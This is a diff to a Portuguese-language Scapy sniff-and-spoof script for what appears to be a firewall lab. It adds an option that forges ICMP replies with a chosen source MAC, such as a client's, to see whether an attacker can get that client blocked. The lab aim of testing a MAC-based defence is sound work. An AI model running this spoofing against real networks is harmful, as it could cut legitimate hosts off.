@@ -15,6 +15,8 @@ não interessam aqui (acontecem fora da firewall, ver limitacoes_e_duvidas.md).
 quem o pedido foi entregue: o gateway 10.9.0.1 no caso do 1.2.3.4, o próprio cliente no
 caso do 10.9.0.5). Serve para testar o limite da defesa baseada no MAC.
 --atraso N: espera N segundos antes de responder (resposta fora do ICMP_TIMEOUT).
+--mac-origem MAC: a resposta sai com este MAC de origem (ex.: o do cliente, para testar se o
+atacante consegue pôr o cliente bloqueado pela firewall).
 """
 import argparse
 import time
@@ -34,11 +36,11 @@ def responder(pkt, args):
                 / bytes(icmp.payload))
     if args.atraso:
         time.sleep(args.atraso)
-    if args.mac_forjado:
+    if args.mac_forjado or args.mac_origem:
         # O pedido saiu da firewall para o next hop: Ether.dst do pedido é o MAC que a
         # firewall espera ver na resposta; Ether.src é o MAC da própria firewall (eth-ext).
-        sendp(Ether(src=pkt[Ether].dst, dst=pkt[Ether].src) / resposta, iface=INTERFACE, verbose=0)
-        mac = pkt[Ether].dst
+        mac = args.mac_origem or pkt[Ether].dst
+        sendp(Ether(src=mac, dst=pkt[Ether].src) / resposta, iface=INTERFACE, verbose=0)
     else:
         send(resposta, verbose=0)   # o kernel escolhe o MAC: o verdadeiro do atacante
         mac = "verdadeiro"
@@ -50,6 +52,7 @@ def main():
     p = argparse.ArgumentParser(description="Sniff-and-then-Spoof para o lab TP4")
     p.add_argument("--mac-forjado", action="store_true", help="usar o MAC do next hop como origem")
     p.add_argument("--atraso", type=float, default=0, help="segundos antes de responder")
+    p.add_argument("--mac-origem", help="MAC de origem a usar nas respostas (ex.: o do cliente)")
     args = p.parse_args()
     print(f"[sniff-spoof] à escuta na {INTERFACE} ({FILTRO}); Ctrl-C para parar", flush=True)
     sniff(iface=INTERFACE, filter=FILTRO, prn=lambda pkt: responder(pkt, args), store=False)
